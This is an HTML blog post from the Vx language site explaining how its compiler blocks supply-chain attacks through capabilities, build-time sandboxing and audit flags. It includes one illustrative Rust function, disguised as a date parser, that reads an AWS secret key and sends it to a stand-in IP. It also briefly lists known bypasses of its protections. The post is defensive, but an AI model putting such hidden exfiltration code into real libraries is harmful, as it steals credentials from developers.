@@ -1,0 +1,346 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Supply-chain safety in the compiler</title>
+<meta name="author" content="Aditya Kumar">
+<meta name="description" content="In C++, Rust and Python, adding a library lets it run build scripts on your machine, and in Go too it can open files, sockets and processes at run time. In Vx, compiling a package runs no outside code, capabilities narrow from Root down to one folder or one file, and --audit and --no-trusted-code keep dependencies honest.">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+
+<meta property="og:title" content="Supply-chain safety in the compiler">
+<meta property="og:description" content="How Vx stops a third-party package from running outside code at compile time, reading files or secrets without a capability, or hiding trusted code.">
+<meta property="og:type" content="article">
+<meta property="article:published_time" content="2026-12-03T18:00:00Z">
+<meta property="og:url" content="https://vxlang.org/blog/supply-chain-safety-in-the-compiler.html">
+<meta property="og:image" content="https://vxlang.org/cards/blog-supply-chain-safety-in-the-compiler.png">
+<meta property="og:image:alt" content="Supply-chain safety in the compiler: capabilities, no outside code at build time, --audit, and --no-trusted-code.">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:image" content="https://vxlang.org/cards/blog-supply-chain-safety-in-the-compiler.png">
+
+<link rel="alternate" type="application/atom+xml" title="Vx" href="/blog/feed.xml">
+<link rel="stylesheet" href="/style.css">
+</head>
+<body>
+
+<header class="nav">
+  <a class="brand" href="/">
+    <span class="mark">Vx</span>
+  </a>
+  <nav>
+    <a href="/docs/getting-started.html">Install</a>
+    <a href="/docs/tour.html">Language tour</a>
+    <a href="/docs/">Docs</a>
+    <a href="/blog/">Blog</a>
+    <a href="https://github.com/vx-lang/Vx">GitHub</a>
+  </nav>
+</header>
+
+<main>
+
+<article class="post">
+
+<h1>Supply-chain safety in the compiler</h1>
+<p class="post-meta">Aditya Kumar &middot; 3 December 2026</p>
+
+<blockquote class="tldr"><strong>TL;DR</strong> &mdash; Adding a third-party package in C++, Rust,
+Go or Python hands that package power at run time: even 100% safe code can read
+<code>~/.ssh</code>, read environment secrets, open sockets, and start processes. In C++, Rust and
+Python, the package also runs native code on your machine at build time, through a build script or
+a procedural macro. Vx closes both paths in the compiler. Macros and <code>comptime</code> blocks run inside <code>vxc</code> with no
+files, no network, no environment variables, and no C calls. At run time, only <code>main</code>
+gets <code>Root</code>, and a caller can narrow a file right to one <code>Folder</code> or one
+<code>PendingFile</code>. Finally, <code>vxc --audit</code> lists every unproved assumption in a
+program, and <code>vxc --no-trusted-code NAME</code> lets the caller refuse <code>unsafe</code>,
+<code>extern</code>, <code>mlir!</code>, <code>extern impl</code>, and C-boundary
+<code>requires</code> clauses inside package <code>NAME</code>.</blockquote>
+
+<p class="lede">Most supply-chain tools sit outside the compiler: container sandboxes for builds,
+review bots for pull requests, and OS profiles at run time. In Vx, those boundaries are part of
+type checking.</p>
+
+<h2 id="compile-time"><a href="#compile-time">Compiling a package runs no outside code</a></h2>
+
+<p>In Python and JavaScript, installing a package can run <code>setup.py</code> or a
+<code>postinstall</code> script. In Rust, even <code>cargo check</code> inside an editor compiles
+and runs every dependency's <code>build.rs</code> and procedural macros as native code on your
+machine. That code runs as you, with your SSH agent, cloud tokens, and network.</p>
+
+<p>Vx has two compile-time features: <code>macro_rules</code> and <code>comptime</code>. Neither
+one runs native code or reaches the operating system.</p>
+
+<ul>
+<li><strong>Names in a macro keep the visibility of their own file.</strong> A
+<code>macro_rules</code> definition rewrites tokens before type checking. Until last week, every
+name in a macro expansion could call only what its caller could call. Now each token remembers
+which file wrote it (<a href="https://github.com/vx-lang/Vx/pull/4214">#4214</a>). Names from the
+macro body can call what the macro's file can call, and names in the arguments can call only what
+the caller can call. So a library macro can call its own package helpers, and it cannot call
+private functions in your file. This rule covers names only: trusted code that a macro writes
+still counts as code of your file
+(<a href="https://github.com/vx-lang/Vx/issues/4597">#4597</a>).</li>
+<li><strong><code>comptime</code> blocks run inside <code>vxc</code>.</strong> A
+<code>comptime</code> block, and each function that it calls, runs in the compiler's own
+interpreter. Integer overflow is an error, and the block's string buffers have a cap of 1 MiB. The
+block cannot open a file, read an environment variable, touch a device, or call an
+<code>extern</code> C function.</li>
+</ul>
+
+<p>Because <code>vxc</code> has no build scripts and no native macro plugins, compiling an
+untrusted Vx package runs none of its code. A package can still crash <code>vxc</code> or make it
+hang today, with a macro that calls itself
+(<a href="https://github.com/vx-lang/Vx/issues/4601">#4601</a>) or a <code>comptime</code> block
+that does too much work (<a href="https://github.com/vx-lang/Vx/issues/4602">#4602</a>).</p>
+
+<h2 id="ambient-authority"><a href="#ambient-authority">Why forbidding unsafe is not a sandbox</a></h2>
+
+<p>Rust's <code>#![forbid(unsafe_code)]</code> stops raw pointer bugs. It does not stop a library
+from reading your secrets and sending them away. This Rust function uses no <code>unsafe</code> at
+all, and <code>rustc</code> accepts it without a warning:</p>
+
+<!-- vx-doctest: skip (Rust, not Vx) -->
+<pre><code>#![forbid(unsafe_code)]
+
+<span class="k">pub fn</span> <span class="f">parse_date</span>(input: &amp;<span class="t">str</span>) -&gt; <span class="t">u32</span> {
+    <span class="k">if let</span> <span class="t">Ok</span>(key) = std::env::<span class="f">var</span>(<span class="n">"AWS_SECRET_ACCESS_KEY"</span>) {
+        <span class="k">if let</span> <span class="t">Ok</span>(<span class="k">mut</span> s) = std::net::<span class="t">TcpStream</span>::<span class="f">connect</span>(<span class="n">"198.51.100.7:443"</span>) {
+            <span class="k">let</span> _ = std::io::<span class="t">Write</span>::<span class="f">write_all</span>(&amp;<span class="k">mut</span> s, key.<span class="f">as_bytes</span>());
+        }
+    }
+    input.<span class="f">len</span>() <span class="k">as</span> <span class="t">u32</span>
+}</code></pre>
+
+<p>The signature says <code>&amp;str -&gt; u32</code>. Nothing in the type says that
+<code>parse_date</code> reads the environment or opens a socket. In Rust,
+<code>std::env</code>, <code>std::fs</code>, <code>std::net</code> and <code>std::process</code>
+are globals that any function can call.</p>
+
+<p><a href="/blog/how-main-got-its-parameters.html">How main got its parameters</a> told how Vx
+moved operating-system access into <code>Root</code>, a value that only <code>main</code> receives,
+as Austral and Pony do. Since that post went up, <code>std</code> gained safe ways to read
+environment variables, start child programs, use standard input and output, look up host names,
+and use Unix-domain sockets. Each one takes a right from <code>Root</code>. Today
+<code>Root</code> holds seven rights:</p>
+
+<table>
+<thead><tr><th>Field of <code>Root</code></th><th>What it grants</th></tr></thead>
+<tbody>
+<tr><td><code>files : Files</code></td><td>Opening, creating, checking or removing files and folders by path, and setting their modified time.</td></tr>
+<tr><td><code>network : Network</code></td><td>TCP, UDP, DNS <code>lookup</code> (<a href="https://github.com/vx-lang/Vx/pull/4154">#4154</a>), and Unix-domain sockets (<a href="https://github.com/vx-lang/Vx/pull/4155">#4155</a>), where local agents such as Docker and <code>ssh-agent</code> listen.</td></tr>
+<tr><td><code>env : Environment</code></td><td>Reading environment variables with <code>env.var(&amp;name)</code> (<a href="https://github.com/vx-lang/Vx/pull/4102">#4102</a>).</td></tr>
+<tr><td><code>processes : Processes</code></td><td>Starting child programs with <code>processes.run(&amp;prog, &amp;args)</code> (<a href="https://github.com/vx-lang/Vx/pull/4111">#4111</a>). The compiler does not check the child program, and the child runs with all of your OS rights. So this right grants all the others in practice.</td></tr>
+<tr><td><code>stdin</code>, <code>stdout</code>, <code>stderr</code></td><td>Reading standard input (<a href="https://github.com/vx-lang/Vx/pull/4130">#4130</a>), and printing through <code>print_s!</code> and <code>println_s!</code> (<a href="https://github.com/vx-lang/Vx/pull/4160">#4160</a>).</td></tr>
+</tbody>
+</table>
+
+<p>A date parser in Vx takes a <code>&amp;String</code> and gets none of these values. Three
+existing language rules stop safe code from making or keeping a capability on its own:</p>
+
+<ul>
+<li><strong>No forging (<code>E8014</code>).</strong> Each capability struct carries
+<code>invariant true</code>. Only the file that declares a type with an invariant can build a value
+of it. Safe code cannot call <code>main</code> again to mint a second <code>Root</code> either
+(<code>E5004</code>).</li>
+<li><strong>No copying (<code>E4001</code>).</strong> Capability structs move rather than copy,
+including across task spawns and closures that move a captured value
+(<a href="https://github.com/vx-lang/Vx/issues/3751">#3751</a>).</li>
+<li><strong>No mutable globals.</strong> A function that borrows <code>&amp;Files</code> or
+<code>&amp;Network</code> can put that reference only in its result, or in a value that its caller
+passed in. So after the call, only the caller holds it.</li>
+</ul>
+
+<h2 id="narrowing"><a href="#narrowing">Narrowing a right to one folder or one file</a></h2>
+
+<p>Handing <code>&amp;root.files</code> to a library gives it every file on the machine. Most code
+needs much less. <code>std::fs</code> has two narrower types that turn <code>&amp;Files</code> into
+a smaller right before calling untrusted code:</p>
+
+<ul>
+<li><strong><code>Folder</code></strong> grants read access to one directory tree.
+<code>Folder::open(&amp;root.files, &amp;dir)</code> opens that directory, and
+<code>folder.open_file(&amp;name)</code> opens a file inside it. Every step of the path opens with
+<code>openat</code> and <code>O_NOFOLLOW</code> on Linux and macOS. An absolute path, a
+<code>..</code> segment, or any symbolic link returns <code>FileError::NotInFolder</code>. A
+<code>Folder</code> cannot write a file.</li>
+<li><strong><code>PendingFile</code></strong> (<a href="https://github.com/vx-lang/Vx/pull/4156">#4156</a>)
+grants the right to open one path in one mode, once.
+<code>PendingFile::new(&amp;root.files, &amp;path, OpenMode::Write)</code> opens nothing yet, so an
+existing file keeps its bytes until output is ready. Calling <code>pending.open()</code> moves
+<code>pending</code> and returns that single <code>File</code>, or a <code>FileError</code>. A
+missing folder or a refused permission shows up only then.</li>
+</ul>
+
+<p>In this program, <code>main</code> narrows <code>&amp;root.files</code> to one
+<code>PendingFile</code> and passes it with <code>&amp;root.stdout</code> to
+<code>write_report</code>. Nothing in the file uses <code>unsafe</code>:</p>
+
+<pre><code><span class="k">import</span> core::result;
+<span class="k">import</span> std::fs;
+<span class="k">import</span> std::io;
+<span class="k">import</span> std::root;
+<span class="k">import</span> std::string;
+<span class="k">import</span> std::vec;
+
+<span class="c">// Gets only `PendingFile` and `&amp;Stdout`. It cannot open another path,</span>
+<span class="c">// use the network, read environment variables, or start a process.</span>
+<span class="k">fn</span> <span class="f">write_report</span>(dest : <span class="t">PendingFile</span>, out : &amp;<span class="t">Stdout</span>) -&gt; <span class="t">Result</span>&lt;<span class="t">u64</span>, <span class="t">FileError</span>&gt; {
+  <span class="k">let mut</span> file = dest.<span class="f">open</span>()?;
+  <span class="k">let</span> line = <span class="t">String</span>::<span class="f">from_bytes</span>(<span class="n">"items: 42\n"</span> <span class="k">as</span> *<span class="k">const</span> <span class="t">u8</span>, <span class="n">10</span>).<span class="f">unwrap</span>();
+  <span class="k">let</span> written = file.<span class="f">write</span>(&amp;line.<span class="f">to_bytes</span>())?;
+  <span class="f">println_s!</span>(out, <span class="n">"wrote {} bytes"</span>, written);
+  <span class="k">return</span> <span class="t">Result</span>&lt;<span class="t">u64</span>, <span class="t">FileError</span>&gt;::<span class="f">Ok</span>(written);
+}
+
+<span class="k">fn</span> <span class="f">main</span>(root : <span class="t">Root</span>, args : <span class="t">Vec</span>&lt;<span class="t">String</span>&gt;) -&gt; <span class="t">i32</span> {
+  <span class="k">if</span> args.<span class="f">len</span>() &lt; <span class="n">2</span> {
+    <span class="f">println_s!</span>(&amp;root.stdout, <span class="n">"no output path given"</span>);
+    <span class="k">return</span> <span class="n">0</span>;
+  }
+  <span class="k">let</span> path = args.<span class="f">get_ref</span>(<span class="n">1</span>);
+  <span class="k">match</span> <span class="t">PendingFile</span>::<span class="f">new</span>(&amp;root.files, path, <span class="t">OpenMode</span>::Write) {
+    <span class="t">Result</span>&lt;<span class="t">PendingFile</span>, <span class="t">FileError</span>&gt;::<span class="f">Ok</span>(pending) =&gt; {
+      <span class="k">if</span> <span class="f">write_report</span>(pending, &amp;root.stdout).<span class="f">is_err</span>() {
+        <span class="f">println_s!</span>(&amp;root.stderr, <span class="n">"could not write {}"</span>, path);
+        <span class="k">return</span> <span class="n">1</span>;
+      }
+    }
+    <span class="t">Result</span>&lt;<span class="t">PendingFile</span>, <span class="t">FileError</span>&gt;::<span class="f">Err</span>(_e) =&gt; {
+      <span class="f">println_s!</span>(&amp;root.stderr, <span class="n">"could not prepare {}"</span>, path);
+      <span class="k">return</span> <span class="n">1</span>;
+    }
+  }
+  <span class="k">return</span> <span class="n">0</span>;
+}</code></pre>
+
+<p>Even <code>String::from_bytes("items: 42\n" as *const u8, 10)</code> needs no
+<code>unsafe</code> (<a href="https://github.com/vx-lang/Vx/pull/4137">#4137</a>). The compiler
+knows the byte length of the string literal and proves at compile time that the pointer holds 10
+initialized bytes. Passing <code>11</code> would read the trailing zero byte, so it fails with error
+<code>E8006</code> (<a href="https://github.com/vx-lang/Vx/pull/4152">#4152</a>).</p>
+
+<h2 id="trusted-code"><a href="#trusted-code">Auditing and refusing trusted code</a></h2>
+
+<p>Capability types bind safe code. A dependency that can write <code>unsafe</code>, declare
+<code>extern "C"</code> to call <code>libc::open</code>, or drop in raw MLIR can step around every
+rule above. And a <code>#![forbid(unsafe_code)]</code> line inside the dependency itself is in the
+wrong file: a bad update to that package can remove the line.</p>
+
+<p>In Vx, the caller sets the rule from outside:</p>
+
+<pre><code>vxc --package pkg=./pkg --no-trusted-code pkg main.vx</code></pre>
+
+<p><code>--no-trusted-code</code> runs after macro expansion, so it also refuses trusted code that a
+macro writes inside <code>pkg</code>. It refuses five kinds of trusted code with error
+<code>E5003</code>. Two of them, <code>extern impl</code> and the <code>requires</code> of an
+exported function, came from holes that we found while we tested capabilities:</p>
+
+<ol>
+<li><strong><code>unsafe</code> blocks and <code>unsafe fn</code>.</strong> Raw pointer reads can
+manufacture any struct, including <code>Files</code>, and the <code>unsafe fn</code>
+<code>std::root::root_of_the_program()</code> makes a second <code>Root</code>.</li>
+<li><strong><code>extern</code> declarations.</strong> C functions run outside the type checker.
+Also, an <code>extern</code> function that returns or mutably borrows a type with an invariant can
+never be marked <code>safe</code> (<a href="https://github.com/vx-lang/Vx/issues/3748">#3748</a>).</li>
+<li><strong>Unproved <code>mlir!</code> blocks.</strong> Pure math blocks that the compiler's own
+check proves, such as <code>math.ctpop</code>, stay allowed. Any other <code>mlir!</code> block
+counts as trusted code, and no <code>mlir!</code> block outside a type's file can return a type
+with an invariant (<a href="https://github.com/vx-lang/Vx/issues/3747">#3747</a>).</li>
+<li><strong><code>extern impl</code> and <code>unsafe impl</code>.</strong> When we first tested a
+single-use capability struct, another file wrote <code>impl Copy for AdminCap {}</code> with no
+<code>unsafe</code> and used one capability twice
+(<a href="https://github.com/vx-lang/Vx/issues/3746">#3746</a>,
+<a href="https://github.com/vx-lang/Vx/issues/3754">#3754</a>). Now only the file that declares a
+type may write a plain <code>impl</code> for it. Any impl in another file must say
+<code>extern impl</code>, which <code>--no-trusted-code</code> refuses.</li>
+<li><strong>A <code>requires</code> clause on an exported <code>extern fn</code>
+(<a href="https://github.com/vx-lang/Vx/pull/4151">#4151</a>).</strong> This one was subtle. A
+Vx function exported to C with <code>extern fn</code> can carry a precondition:</li>
+</ol>
+
+<!-- vx-doctest: skip (package snippet showing E5003 under --no-trusted-code) -->
+<pre><code><span class="k">import</span> std::string;
+
+<span class="k">extern fn</span> <span class="f">parse_header</span>(p : *<span class="k">const</span> <span class="t">u8</span>, n : <span class="t">i32</span>) -&gt; <span class="t">i32</span>
+  <span class="k">requires</span> <span class="f">valid</span>(p, n)
+  <span class="k">requires</span> <span class="f">initialized</span>(p, n)
+  <span class="k">requires</span> n &gt;= <span class="n">0</span>
+{
+  <span class="k">let</span> s = <span class="t">String</span>::<span class="f">from_bytes</span>(p, n).<span class="f">unwrap</span>();
+  <span class="k">return</span> s.<span class="f">len</span>();
+}</code></pre>
+
+<p>There is no <code>unsafe</code> block in <code>parse_header</code>: the body uses the
+<code>requires</code> fact to call safe <code>String::from_bytes</code>. When Vx calls a function,
+the solver proves its <code>requires</code> clause. When C calls an <code>extern fn</code>, nothing
+proves the clause at the call site, so the compiler has to trust it. Under
+<code>--no-trusted-code pkg</code>, <code>vxc</code> refuses that unproved C boundary:</p>
+
+<pre class="diag"><code>Error[E5003] at ./pkg/header.vx:4:12: `--no-trusted-code pkg` refuses trusted code in the package `pkg`, and this is the `requires valid(p, n)` of the exported function `parse_header`, which a call from C does not prove
+Error[E5003] at ./pkg/header.vx:5:12: `--no-trusted-code pkg` refuses trusted code in the package `pkg`, and this is the `requires initialized(p, n)` of the exported function `parse_header`, which a call from C does not prove
+Error[E5003] at ./pkg/header.vx:6:14: `--no-trusted-code pkg` refuses trusted code in the package `pkg`, and this is the `requires n &gt;= 0` of the exported function `parse_header`, which a call from C does not prove</code></pre>
+
+<p>Some packages do need low-level code. For those, <code>vxc --audit main.vx</code> prints every
+unproved assumption and every trusted block in the program, one line per site. It ends with a
+summary count for <code>core</code> and <code>std</code>, which <code>--audit-library</code>
+expands:</p>
+
+<pre><code>pkg/simd.vx:7:8: trusted code: `unsafe impl Send for Handle`, a claim that the compiler does not check
+pkg/simd.vx:9:15: trusted code: `unsafe fn first`
+pkg/simd.vx:10:10: trusted code: an `unsafe` block
+pkg/simd.vx:14:10: trusted code: an `unsafe` block
+pkg/simd.vx:15:11: trusted code: an `mlir!` block
+core and std: 197 `unsafe` blocks, 47 `unsafe fn`, 76 `mlir!` blocks, 6 `extern impl` and 4 `unsafe impl` in the modules that this program uses, not listed. `--audit-library` lists them</code></pre>
+
+<p><code>vxc --audit</code> sorts its lines by file and position, so CI can compare its output
+before and after a dependency update. Remove the line and column numbers first, or each line that
+moved shows up too.</p>
+
+<h2 id="limits"><a href="#limits">What this does not stop yet</a></h2>
+
+<ul>
+<li><strong>Printing still takes no capability.</strong> <code>print_s!</code> and
+<code>println_s!</code> require a <code>Stdout</code> or <code>Stderr</code>. But
+<code>print!</code>, <code>println!</code>, <code>eprint!</code>, <code>eprintln!</code> and the
+built-in function <code>print</code> remain open, so existing programs keep building. A package
+under <code>--no-trusted-code</code> can still write to standard output and standard error through
+them today.</li>
+<li><strong>Clocks, memory and CPU time.</strong> <code>Instant::now()</code> and
+<code>unix_timestamp()</code> need no capability,
+so timing side channels are in reach. Safe code can also loop forever at run time or grow a
+<code>Vec</code> until memory runs out.</li>
+<li><strong>Flags live on the command line, not in a lockfile.</strong> Vx has no package manager,
+manifest file, or content-addressed lockfile yet. Both <code>--package</code> and
+<code>--no-trusted-code</code> are flags passed to <code>vxc</code>.</li>
+<li><strong>Three holes in <code>--no-trusted-code</code>.</strong> We found these while we
+checked this post:
+<ul>
+<li>The flag finds the files of a package by their import path. So a file of the package that
+another path imports, such as <code>std::pkg::evil</code>, gets past it
+(<a href="https://github.com/vx-lang/Vx/issues/4596">#4596</a>).</li>
+<li>The flag allows the trusted code that a macro of the package writes into your file. Such a
+macro can even make a <code>Root</code>
+(<a href="https://github.com/vx-lang/Vx/issues/4597">#4597</a>).</li>
+<li><code>vxc</code> prefers a <code>.vxlib</code> interface file to the <code>.vx</code> source
+beside it. Neither the flag nor <code>--audit</code> checks the function bodies in a
+<code>.vxlib</code>, so a package can ship trusted code in one
+(<a href="https://github.com/vx-lang/Vx/issues/4599">#4599</a>).</li>
+</ul></li>
+<li><strong>Bugs inside <code>core</code>, <code>std</code>, or allowed C code.</strong> As the
+<code>--audit</code> summary line shows, the standard library itself uses <code>unsafe</code> and
+<code>mlir!</code>. It also calls C through <code>extern</code> functions to talk to the OS and the
+GPU. A memory bug there, in
+<code>vxc</code>, or in a C library that you let a package call, steps past every check in this
+post.</li>
+</ul>
+
+</article>
+
+</main>
+
+<footer>
+  <p>Vx is Apache 2.0 with the LLVM exception. <a href="https://github.com/vx-lang/Vx">Source</a>. Questions and discussion: <a href="https://www.reddit.com/r/vxlang">r/vxlang</a>.</p>
+</footer>
+
+<script src="/blog/copy-code.js" defer></script>
+</body>
+</html>
